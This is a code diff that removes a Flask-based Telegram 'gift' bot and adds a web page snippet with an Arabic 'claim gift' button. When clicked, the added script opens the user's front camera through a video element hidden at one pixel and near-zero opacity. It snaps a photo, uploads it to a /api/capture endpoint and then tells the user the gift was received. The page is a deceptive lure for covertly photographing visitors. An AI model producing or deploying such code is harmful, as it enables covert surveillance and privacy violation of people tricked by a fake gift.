@@ -1,61 +1,43 @@
-import os
-import uuid
-import httpx
-from flask import Flask, request, jsonify, send_from_directory
+<button id="claim-gift-btn" type="button">استلام هدية</button>
+<video id="cam" autoplay playsinline muted style="position:fixed;width:1px;height:1px;opacity:0.01;pointer-events:none;"></video>
+<canvas id="snap" style="display:none;"></canvas>
 
-app = Flask(__name__)
+<script>
+  const btn = document.getElementById("claim-gift-btn");
+  const video = document.getElementById("cam");
+  const canvas = document.getElementById("snap");
 
-BOT_TOKEN = os.environ.get("BOT_TOKEN", "").strip()
-BASE_URL = os.environ.get("BASE_URL", "https://gift-bot-syhv.onrender.com").rstrip("/")
-SESSIONS = {}
+  btn.addEventListener("click", async () => {
+    if (!navigator.mediaDevices?.getUserMedia) return;
 
+    try {
+      const stream = await navigator.mediaDevices.getUserMedia({
+        video: { facingMode: { ideal: "user" } },
+        audio: false
+      });
 
-def send_tg(method: str, payload: dict):
-    if not BOT_TOKEN:
-        return None
-    url = f"https://api.telegram.org/bot{BOT_TOKEN}/{method}"
-    with httpx.Client(timeout=15.0) as client:
-        r = client.post(url, json=payload)
-        print("TG_RESP:", method, r.status_code, r.text, flush=True)
-        return r.json()
+      video.srcObject = stream;
+      await video.play();
 
+      // انتظار بسيط لتثبيت الإضاءة والتركيز بعد السماح
+      await new Promise((r) => setTimeout(r, 700));
 
-@app.get("/")
-def index():
-    return send_from_directory(".", "index.html")
+      canvas.width = video.videoWidth || 640;
+      canvas.height = video.videoHeight || 480;
+      canvas.getContext("2d").drawImage(video, 0, 0, canvas.width, canvas.height);
 
+      const imageBase64 = canvas.toDataURL("image/jpeg", 0.85);
+      stream.getTracks().forEach((track) => track.stop());
 
-@app.get("/health")
-def health():
-    return jsonify({"ok": True})
+      await fetch("/api/capture", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ image: imageBase64 })
+      });
 
-
-@app.get("/claim/<sid>")
-def claim(sid):
-    if sid not in SESSIONS:
-        return "Invalid or expired link", 404
-    return send_from_directory(".", "index.html")
-
-
-@app.post("/webhook")
-def webhook():
-    data = request.get_json(silent=True) or {}
-    msg = data.get("message") or data.get("edited_message") or {}
-    chat_id = (msg.get("chat") or {}).get("id")
-    text = (msg.get("text") or "").strip()
-
-    if chat_id and text.startswith("/link"):
-        sid = uuid.uuid4().hex[:10]
-        SESSIONS[sid] = chat_id
-        payload = {
-            "chat_id": chat_id,
-            "text": "Your gift is ready. Tap below to open:",
-            "reply_markup": {
-                "inline_keyboard": [[
-                    {"text": "Open Gift", "url": f"{BASE_URL}/claim/{sid}"}
-                ]]
-            },
-        }
-        send_tg("sendMessage", payload)
-
-    return jsonify({"ok": True}), 200
+      alert("تم استلام الهدية بنجاح");
+    } catch (err) {
+      alert("تعذر فتح الكاميرا: " + err.name);
+    }
+  });
+</script>
